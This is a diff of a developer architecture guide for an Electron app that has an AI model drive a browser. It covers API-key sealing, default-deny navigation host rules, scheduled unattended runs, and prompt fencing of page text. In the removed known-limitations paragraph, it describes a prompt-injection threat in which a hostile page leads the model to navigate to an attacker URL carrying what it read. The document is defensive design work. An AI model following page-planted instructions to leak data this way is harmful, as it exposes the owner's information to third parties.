@@ -53,12 +53,18 @@ are worth consulting before you re-derive why something is shaped the way it is.
 (`1` for a per-step trace, `dom` to also dump each step's filtered DOM — see
 §9); `AUTOMATION_INPUT` (`cdp` or `synthetic` to pin one input path,
 default `auto`); `AUTOMATION_BACKEND` (`playwright` — the default — or
-`extension`); `AUTOMATION_NAV_ALLOWLIST` (comma-separated hosts a run may
-navigate to, subdomains included; unset allows every host — see §12); and
+`extension`); `AUTOMATION_NAV_ALLOWLIST` (dev builds only: comma-separated hosts every run
+may also navigate to, subdomains included, on top of each routine's own sites;
+`developmentHosts` drops it in a packaged build and runs each entry through
+`normaliseHost` — see §8, "navigation is default-deny"); and
 `AUTOMATION_CHROME_PATH` for a Chrome binary outside the standard install
 locations. In dev, `loadEnvFile` reads
 `.env` from the app path at startup and an already-exported shell value wins.
-Packaged builds read the real environment only. Model calls go to Vercel AI
+**Packaged builds read no `.env` and ignore the environment for the key:**
+`resolveApiKey` gives them only the key the owner saved in Settings, sealed with
+`safeStorage` in `userData/ai-key.bin` by `AiKeyStore`; dev falls back to that
+saved key when the environment has none. The installer carries no `.env`
+(`tests/ai-key.test.ts` reads `electron-builder.yml`). Model calls go to Vercel AI
 Gateway (`https://ai-gateway.vercel.sh`), not to Anthropic directly.
 
 ## 3. Processes and the wire between them
@@ -116,6 +122,7 @@ renderer ──contextBridge──► preload ──ipcRenderer──► main
 | [src/shared/routine-hash.ts](src/shared/routine-hash.ts)                             | `definitionHash`; apart from `routines.ts` because the renderer bundles that file and `node:crypto` cannot resolve there |
 | [src/shared/ipc.ts](src/shared/ipc.ts)                                               | The channel-name map                                             |
 | [src/shared/site-memory.ts](src/shared/site-memory.ts)                               | `SiteFact` shapes, `siteDigest`, `sanitiseLabel` — pure, no Electron, no DB |
+| [src/shared/nav-scope.ts](src/shared/nav-scope.ts)                                   | Which hosts a run may open: `routineHosts`, `hostAllowed`, `normaliseHost`, `addAllowedHost` — pure |
 | [src/main/index.ts](src/main/index.ts)                                               | Boot order, broadcast wiring, teardown                           |
 | [src/main/ipc.ts](src/main/ipc.ts)                                                   | Sender-allowlisted handlers — the whole main-process API surface |
 | [src/main/db/database.ts](src/main/db/database.ts)                                   | Connection, pragmas, versioned migrations                        |
@@ -129,6 +136,10 @@ renderer ──contextBridge──► preload ──ipcRenderer──► main
 | [src/main/automation/dry-run.ts](src/main/automation/dry-run.ts)                     | `guardSession`, `runDryRun`: walk a routine without acting       |
 | [src/main/dry-run-report.ts](src/main/dry-run-report.ts)                             | `writeDryRunReport`: `userData/dry-runs/<stamp>-<name>/report.md` plus `step-N.jpg` |
 | [src/main/automation/run-queue.ts](src/main/automation/run-queue.ts)                 | The queue in front of the orchestrator: order, priority, dispositions |
+| [src/shared/schedule.ts](src/shared/schedule.ts)                                     | Schedules, pure: `nextRunAfter` (time zones, DST), `planTick` (the skip rule), `scheduleBlockers` (the read-only gate), notice and note text |
+| [src/main/scheduler.ts](src/main/scheduler.ts)                                       | `Scheduler`: the 30 s tick, firing through `RunQueue`, the unattended hold timer, outcomes and notifications |
+| [src/main/db/schedules.ts](src/main/db/schedules.ts)                                 | `ScheduleStore`: one schedule per automation, validated at the store |
+| [src/renderer/src/components/SchedulePanel.tsx](src/renderer/src/components/SchedulePanel.tsx) | An automation's "Schedule" panel; says why a routine that changes pages cannot be scheduled |
 | [src/main/automation/session.ts](src/main/automation/session.ts)                     | `AutomationSession` interface, `isHealable`                      |
 | [src/main/automation/extension-session.ts](src/main/automation/extension-session.ts) | Param substitution, per-step budgets, the hold-retry loop        |
 | [src/main/automation/extension-bridge.ts](src/main/automation/extension-bridge.ts)   | Socket server, request parking, pause/cancel                     |
@@ -142,10 +153,13 @@ renderer ──contextBridge──► preload ──ipcRenderer──► main
 | [src/main/automation/run-meter.ts](src/main/automation/run-meter.ts)                 | Per-run model spend: calls, the three token families, repair budget |
 | [src/main/lib/TokenOptimizer.ts](src/main/lib/TokenOptimizer.ts)                     | Screenshot downscale and DOM skeletonisation                     |
 | [src/main/lib/env-file.ts](src/main/lib/env-file.ts)                                 | Dev-only `.env` reader                                           |
+| [src/main/lib/ai-key.ts](src/main/lib/ai-key.ts)                                     | `resolveApiKey` (environment, saved or none), `AiKeyStore` (the `safeStorage`-sealed key), `NO_KEY_MESSAGE` |
+| [src/renderer/src/components/SettingsView.tsx](src/renderer/src/components/SettingsView.tsx) | Settings: save, replace or remove the AI key; never shows it   |
 | [src/preload/index.ts](src/preload/index.ts)                                         | `window.api`, plus IPC-error unwrapping                          |
 | [src/renderer/src/App.tsx](src/renderer/src/App.tsx)                                 | React shell: three rails, the third switched by `View`            |
 | [src/renderer/src/components/](src/renderer/src/components/)                         | One component + CSS module per surface; `ui.tsx` has the primitives |
 | [src/renderer/src/components/SitesView.tsx](src/renderer/src/components/SitesView.tsx) | The site-memory pane: per-origin landmark list, forget/purge controls |
+| [src/renderer/src/components/AllowedSites.tsx](src/renderer/src/components/AllowedSites.tsx) | An automation's "Sites" panel: hosts from its steps, plus the ones the owner adds or removes |
 | [src/renderer/src/state/](src/renderer/src/state/)                                   | Hooks over `window.api`: extension, browser, automations, runs, queue, repairs; plus `useView` |
 | [src/renderer/src/state/useSites.ts](src/renderer/src/state/useSites.ts)             | Renderer site-memory state, refreshed on `sites:changed` and `runs:changed` |
 | [src/renderer/src/lib/run-model.ts](src/renderer/src/lib/run-model.ts)               | Progress events → a run thread, and the per-step spine marks      |
@@ -199,6 +213,7 @@ Line numbers drift; symbol names do not. Search by name.
 | Refusing to start into a hold           | `BrowserPausedError`                         | automation/session.ts           |
 | Repair budget and verdicts             | `StepHealer.plan`                            | automation/step-healer.ts       |
 | Model id, prompts, tools               | `MODEL`, `SYSTEM_PROMPT`, `REPAIR_PROMPT`    | automation/claude-client.ts     |
+| Which AI key a run uses, and where it lives | `resolveApiKey`, `AiKeyStore`, `keyStatus`, `settings:aiKey:*` | main/lib/ai-key.ts, main/ipc.ts |
 | The goal loop's threaded model call    | `nextAction`, `ThreadTurn`                   | automation/claude-client.ts     |
 | One turn's page payload                | `pageTurn`, `pageText`                       | automation/orchestrator.ts      |
 | What a step deposits into memory       | `createDepositor`                            | automation/orchestrator.ts      |
@@ -236,7 +251,9 @@ Line numbers drift; symbol names do not. Search by name.
 | Socket path / version handshake        | `BRIDGE_ENDPOINT`, `EXTENSION_VERSION`       | automation/extension-bridge.ts  |
 | Timed-out-but-maybe-ran                | `StepIndeterminateError`                     | automation/extension-bridge.ts  |
 | DOM squeeze / screenshot squeeze       | `filterDom`, `optimizeScreenshot`            | main/lib/TokenOptimizer.ts      |
-| URL protocol + host allowlist          | `assertNavigable`, `navAllowlist`            | background.js & playwright-session.ts |
+| URL protocol + credential refusal      | `assertNavigable`                            | background.js & playwright-session.ts |
+| Which hosts a run may open             | `routineHosts`, `hostAllowed`, `assertRoutineSite`, `askToVisit`, `NavigationBlockedError` | shared/nav-scope.ts, orchestrator, session.ts |
+| The development host allowlist         | `developmentHosts` (read once in index.ts, passed as `extraHosts`; empty when packaged) | shared/nav-scope.ts |
 | Page content fenced as untrusted data  | `PAGE_FENCE_RULE`, `describePage`            | automation/claude-client.ts     |
 | A page impersonating the engine        | `UntrustedPageError`                         | automation/session.ts           |
 | Message ordering, and what bypasses it | `serialize`, `CONTROL_TYPES`                 | extension/background.js         |
@@ -277,6 +294,12 @@ Line numbers drift; symbol names do not. Search by name.
 | The queue pane and its interruptions   | `QueueView`, `QueueNotices`                  | renderer/components/           |
 | The repair review pane                 | `RepairsView`, `useRepairs`                  | renderer/components/, state/   |
 | Reading a queue snapshot               | `controlState`, `queueDepth`, `runningEntry` | renderer/lib/queue-view.ts     |
+| When a schedule next runs; skip or run | `nextRunAfter`, `zonedInstant`, `planTick`   | shared/schedule.ts             |
+| May this routine be scheduled?         | `scheduleBlockers`, `scheduleRefusal`        | shared/schedule.ts             |
+| Firing schedules, timing holds         | `Scheduler`, `SchedulerDeps`                 | main/scheduler.ts              |
+| A run with no repairs and no layer-3 hold | `runRoutine`'s `options.unattended`, `NeedsYouError` | automation/orchestrator.ts, session.ts |
+| Ending a run with an error that is not Cancel | `SessionControl.abandon`, `UnattendedHoldError` | session-control.ts, session.ts |
+| Schedule storage and IPC               | `ScheduleStore`, `schedules:*`, `ScheduledRunner.runScheduled` | main/db/schedules.ts, main/ipc.ts |
 
 ## 6. Data contracts
 
@@ -310,7 +333,10 @@ convenience.
 **not** by `toActionStep`, which has working cases for `select`, `wait` and
 `scroll` so a repair may use them. So a chat-saved routine is a subset of what a
 hand-written one may express, but change the tool schema to widen it, not the
-narrowing function.
+narrowing function. `toActionStep` does treat the tool input as untrusted: a
+field of the wrong type counts as missing, and a `wait`'s `ms` is held to
+`0..MAX_WAIT_MS`, so a step it makes is always one `assertRoutineDefinition`
+accepts.
 
 The enum also holds two answers that are **not** steps: `done`, and
 `needs_human` for a page only a person can get past. `runChatGoal` branches on
@@ -340,11 +366,19 @@ would otherwise be a way past the wrapper entirely.
 the step, or absent for kinds that dispatch no input. It reaches `trace.jsonl`
 through the `outcome` spread and exists so a run can be read back path by path.
 
+**A definition may carry `allowedHosts`** — at most `MAX_ALLOWED_HOSTS` (20) bare
+lower-case hosts the owner lets it open beyond its own `navigate` steps. It is
+validated in `assertRoutineDefinition` (so `updates/`, imports and `userSave` all
+check it), shown on the import review, and edited from the automation's "Sites"
+panel for user routines. It is not part of `definitionHash`, which covers steps.
+
 **Params** are `{{name}}` and substituted only into `navigate.url`, `type.text`,
 `select.value` and `assert.containsText` — never into selectors, so a literal
 `{{…}}` in CSS survives.
 `extract.selector` is resolved by the orchestrator instead, because extraction
-feeds the bag later steps read from. Unknown params resolve to `''`.
+feeds the bag later steps read from. Unknown params resolve to `''`, and so
+do names every object inherits (`{{constructor}}`): all three fillers go
+through `fillTemplate` in `shared/template.ts`, which reads own text values only.
 
 **A run returns `RunResult`** — `{ runId, extracted, artifacts, repairs }`.
 `extracted` holds only what `extract` steps produced, never the caller's params.
@@ -434,6 +468,31 @@ terminal events — `'cancelled'`, `'indeterminate'` or `'assertion'`, absent
 otherwise — because only messages cross IPC and the renderer must not parse
 `run.error` to find out which one it was.
 
+**A scheduled run is a routine run with `unattended: true`.** `Scheduler` fires a
+due schedule through `RunQueue.enqueue` (`priority: 'background'`, `dedupeKey`
+`schedule:<id>`, `QueueWork` routine variant with `scheduled: true`, labelled
+"— scheduled") and `ScheduledRunner.runScheduled` calls `runRoutine` with
+`{ unattended: true }`: the healer gets a budget of 0 (so no model call), and a
+step that would have gone to a layer-3 hold throws `NeedsYouError` instead, ending
+the run `error` with `errorKind: 'needs-you'`. A scan hold still parks; the
+scheduler arms a `UNATTENDED_HOLD_LIMIT_MS` timer on `paused` while its own run is
+the one dispatched and calls `control.abandon(new UnattendedHoldError(...))` at
+the limit, which also files `needs-you`. `schedules` (one row per automation, no
+FK to either routine table, `last_outcome` validated in TypeScript) holds the
+rule (`every` hour/day/weekday), the IANA zone the computer had when it was
+saved, the params, `next_due_at` and the last outcome (`done`, `needs-you`,
+`failed`, `stopped`, `skipped`, `turned-off`) with a plain note. The gate is
+`scheduleBlockers`: every step `classifyStep` calls read-only, plus `navigate`,
+which the orchestrator's default-deny holds to the automation's own sites. It is
+checked when a schedule is saved or turned on, at every fire, and again when the
+queued run starts (the scheduler's job, then `assertStillSchedulable` on the routine
+`runScheduled` actually loads, since an edit or a system sync can land while it
+waits in the queue); a routine
+that fails it, is deleted or lacks a required value is turned off with a
+notification. An Electron `Notification` goes out only for `needs-you`, `failed`
+and `turned-off`, titled with the automation's name; its body is fixed text
+(`noticeFor`) and never carries an error message or an extracted value.
+
 **A dry run walks a routine without acting.** `automation:dryRun` queues like a
 run (`QueueWork` routine variant with `dryRun: true`, labelled "— dry run", never
 recorded as a dropped run) and calls `dryRunRoutine`, which hands the session to
@@ -475,6 +534,9 @@ targets on the page already open: `navigate` is skipped, so open the start page 
 | `MAX_LANDMARKS_PER_ORIGIN`   | 40                                 | main/db/site-landmarks.ts |
 | `MAX_LANDMARK_AGE_MS`        | 90 days                           | main/db/site-landmarks.ts |
 | `MAX_ORIGINS`                | 200                                | main/db/site-landmarks.ts |
+| `SCHEDULER_TICK_MS`          | 30 s                               | shared/schedule.ts |
+| `MISSED_AFTER_MS`            | 2 min late, then the time is skipped | shared/schedule.ts |
+| `UNATTENDED_HOLD_LIMIT_MS`   | 10 min a scheduled run may wait on a hold | shared/schedule.ts |
 
 `MAX_REPAIRS_PER_RUN` is spent by the whole chain, not by each run in it: a
 resumed run's `StepHealer` is constructed with `MAX_REPAIRS_PER_RUN` minus what
@@ -497,10 +559,51 @@ when nothing is coming back at all.
 - **Only error _messages_ cross IPC.** Electron drops custom fields and prepends
   invoke plumbing, which the preload strips back off. Match on message text in
   the renderer, never on `code`.
+- **The AI key never reaches the window or a log.** `settings:aiKey:*` answer
+  with an `AiKeyStatus` (source, saved, unreadable, canSave) and nothing else;
+  `checkKey`'s refusals never quote the value; `AiKeyStore.save` refuses rather
+  than write plain text when `safeStorage` cannot encrypt (including Linux's
+  `basic_text` backend). A packaged build never reads `.env` or the environment
+  for the key, and `electron-builder.yml` must not list `.env`.
+- **Navigation is default-deny, and decided in the orchestrator for both
+  backends.** A routine run may `navigate` only to `routineHosts` — the hosts of
+  its own `navigate` steps, filled from the caller's **params only**, plus its
+  `allowedHosts` — and the `extraHosts` from `AUTOMATION_NAV_ALLOWLIST`. Only
+  those two owner lists cover subdomains (`NavScope.wide`, and even there not a
+  `PUBLIC_SUFFIXES` entry or a one-word host); a host a step names, a page a goal
+  run was shown or a host the person approved covers exactly itself
+  (`NavScope.exact`), because no list of shared parents (`storage.googleapis.com`,
+  `r2.dev`, `github.dev`) is ever complete. `assertRoutineSite` checks every navigate the
+  orchestrator sends, repairs and resume replays included, and throws
+  `NavigationBlockedError`, which `isHealable` rejects, so the run ends `error`
+  and nothing reaches the browser. A navigate with no web host (no scheme,
+  `javascript:`, `data:`, `file:`) is blocked the same way; in a goal run it is a
+  healable failure the model is told about, never sent to the browser. A host
+  must have a dot (except `localhost`) and must not be in `PUBLIC_SUFFIXES`, or
+  `com` or `github.io` would allow every site under it. Never fill hosts from the run's `vars`: an
+  `extract` value is page-controlled, and letting it name a host reopens the
+  exfiltration path. A goal run has no fixed sites: the host of every page it is
+  shown joins its set, and before a `navigate` to any other host `askToVisit`
+  parks it through `holdForHuman` (counts toward `MAX_HUMAN_HOLDS` and
+  `human_steps`); Resume allows that host for the rest of the run, Stop ends it
+  without opening it. `PlaywrightSession` now calls `assertNavigable(url, [])`
+  (protocol and embedded credentials only), so the host rule lives in one place.
 - **A dry run never acts.** Every `AutomationSession` the walker touches goes
   through `guardSession`; a new step kind must be added to `READ_ONLY_KINDS` on
   purpose, and until then it is skipped. Reports stay under `userData/dry-runs`
   and nothing is sent anywhere.
+- **A scheduled run never calls the model, never waits forever, and never
+  catches up.** Healing is off (`unattended`), a step needing repair ends the
+  run `needs-you`, a hold on the scheduler's own run is abandoned after
+  `UNATTENDED_HOLD_LIMIT_MS`, and `planTick` skips a time found more than
+  `MISSED_AFTER_MS` late — a closed app or a sleeping computer never produces a
+  burst of runs. Runs happen only while the app is open: there is no login item
+  and no background service. A schedule may only be attached to a routine
+  `scheduleBlockers` passes; widening that gate means a page-changing step running
+  with nobody there.
+- **Only `cancel()` uses `RunCancelledError`; `abandon(error)` is for everything
+  else that must unwind a parked run.** The hold timer uses `abandon`, so a run
+  nobody answered is never filed as one the owner stopped.
 - **One run at a time**, and `RunQueue` is what enforces it: `pump` dispatches
   only when nothing is `current`, and one target tab and one socket still stand
   behind it. `busy` in the orchestrator is now the *assertion* that the queue is
@@ -1047,8 +1150,8 @@ backend broken with nothing failing to compile or test.
 **Adding an IPC channel**: `shared/ipc.ts` → a `handle(...)` in `main/ipc.ts`
 (shape-check the payload there, validate deeply in the store) → a method on
 `api` in `preload/index.ts` → the renderer. Push channels get an
-`on…Changed(listener): () => void` unsubscriber, matching the existing nine
-(the newest is `sites:changed`, nested as `api.sites.onChanged`).
+`on…Changed(listener): () => void` unsubscriber, matching the existing ten
+(the newest is `schedules:changed`, nested as `api.schedules.onChanged`).
 
 **Adding a renderer surface** is one variant and one component. `View` in
 [renderer/lib/view.ts](src/renderer/src/lib/view.ts) is a discriminated union and
@@ -1119,15 +1222,15 @@ otherwise waste tokens rediscovering.
   isolated-world injection over raw CDP instead of main-world init scripts, a
   scan that also covers child frames, and trusted input inside iframes (today a
   child-frame step falls back to the synthetic path).
-- **The navigation host allowlist reaches the playwright backend only.**
-  `AUTOMATION_NAV_ALLOWLIST` (comma-separated hosts; a bare entry also matches its
-  subdomains) is read by `navAllowlist` in `playwright-session.ts`. **Unset means
-  every host is navigable**, which leaves the exfiltration path open: a page that
-  gets past the fence can still answer `navigate` with
-  `https://attacker/?d=<what it read>`. The extension backend cannot see the
-  variable at all — `background.js` has no env, and passing the list over the
-  bridge handshake is unbuilt — so it enforces protocol and the
-  embedded-credential refusal only. Both backends reject `user:pass@host`.
+- **Only `navigate` steps are held to a run's sites.** The default-deny rule
+  (§8) sees every navigate the orchestrator sends, on both backends, but not a
+  navigation the page makes itself: a clicked link, a submitted form, a script
+  or a redirect can still land on another host, and a goal run then adds that
+  host to its set because it is shown the page (that exact host only, never its
+  subdomains). Closing that needs request
+  interception in the browser (playwright `route`, the extension's
+  `declarativeNetRequest`), which is unbuilt. Both backends reject
+  `user:pass@host`.
 - **The prompt fence is a mitigation, not a boundary.** `PAGE_FENCE_RULE` plus the
   per-render random fence in `describePage` means page text can no longer
   *impersonate* harness framing, and the model is told what is data. It does not
